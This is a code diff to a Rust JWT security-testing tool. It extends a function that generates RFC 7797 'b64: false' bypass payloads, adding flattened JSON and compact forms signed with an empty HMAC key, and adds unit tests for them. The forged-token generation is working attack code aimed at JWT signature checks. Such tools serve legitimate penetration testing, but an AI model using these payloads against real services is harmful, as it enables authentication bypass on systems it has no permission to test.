@@ -474,7 +474,8 @@ pub fn generate_crit_payload(token: &str) -> Result<Vec<String>> {
 
 /// Generate RFC 7797 unencoded payload (`b64: false`) attack payloads.
 pub fn generate_b64_payload(token: &str) -> Result<Vec<String>> {
-    let claims_part = extract_claims_part(token)?;
+    let TokenParts { claims_part, .. } = split_token(token)?;
+    let raw_payload = String::from_utf8(general_purpose::URL_SAFE_NO_PAD.decode(claims_part)?)?;
 
     let variants: Vec<serde_json::Value> = vec![
         json!({ "alg": "HS256", "typ": "JWT", "b64": false, "crit": ["b64"] }),
@@ -487,6 +488,25 @@ pub fn generate_b64_payload(token: &str) -> Result<Vec<String>> {
     for header in variants {
         payloads.push(encode_header_with_claims(&header, claims_part)?);
     }
+
+    // RFC 7797 signs the UTF-8 payload bytes directly, rather than its
+    // base64url representation. JSON serialization can carry periods safely;
+    // compact serialization cannot because `.` separates its three parts.
+    let protected = json!({ "alg": "HS256", "typ": "JWT", "b64": false, "crit": ["b64"] });
+    let protected_b64 =
+        general_purpose::URL_SAFE_NO_PAD.encode(serde_json::to_string(&protected)?.as_bytes());
+    let signing_input = format!("{protected_b64}.{raw_payload}");
+    let signature = sign_hmac(&signing_input, b"", "HS256")?;
+    payloads.push(serde_json::to_string(&json!({
+        "protected": protected_b64.clone(),
+        "payload": raw_payload.clone(),
+        "signature": signature.clone(),
+    }))?);
+
+    if !raw_payload.contains('.') {
+        payloads.push(format!("{signing_input}.{signature}"));
+    }
+
     info!("Generated b64 (RFC 7797) bypass payloads");
     Ok(payloads)
 }
@@ -2907,10 +2927,45 @@ mod tests {
         }));
 
         let b64 = generate_b64_payload(DUMMY_TOKEN).expect("b64 ok");
-        assert!(b64.iter().all(|p| {
+        assert!(b64.iter().take(3).all(|p| {
             get_header_from_token(p).and_then(|h| h.get("b64").and_then(|v| v.as_bool()))
                 == Some(false)
         }));
+
+        let raw_json: Value = b64
+            .iter()
+            .find_map(|payload| serde_json::from_str(payload).ok())
+            .expect("Flattened JSON serialization with raw payload");
+        let raw_payload = String::from_utf8(
+            URL_SAFE_NO_PAD
+                .decode(DUMMY_TOKEN.split('.').nth(1).unwrap())
+                .unwrap(),
+        )
+        .unwrap();
+        assert_eq!(raw_json["payload"], raw_payload);
+        let protected = raw_json["protected"].as_str().expect("protected header");
+        let decoded_header: Value =
+            serde_json::from_slice(&URL_SAFE_NO_PAD.decode(protected).expect("protected base64"))
+                .expect("protected JSON");
+        assert_eq!(decoded_header["b64"], false);
+        assert_eq!(decoded_header["crit"], json!(["b64"]));
+        let signing_input = format!(
+            "{protected}.{}",
+            raw_json["payload"].as_str().expect("raw payload")
+        );
+        let expected_signature =
+            URL_SAFE_NO_PAD.encode(hmac_sha256::HMAC::mac(signing_input.as_bytes(), b""));
+        assert_eq!(raw_json["signature"], expected_signature);
+
+        let compact = b64
+            .iter()
+            .find(|payload| {
+                payload.split('.').count() == 3
+                    && payload.split('.').nth(1) == Some(raw_payload.as_str())
+            })
+            .expect("compact b64=false serialization");
+        assert_eq!(compact.split('.').count(), 3);
+        assert_eq!(compact.split('.').nth(2), Some(expected_signature.as_str()));
     }
 
     #[test]
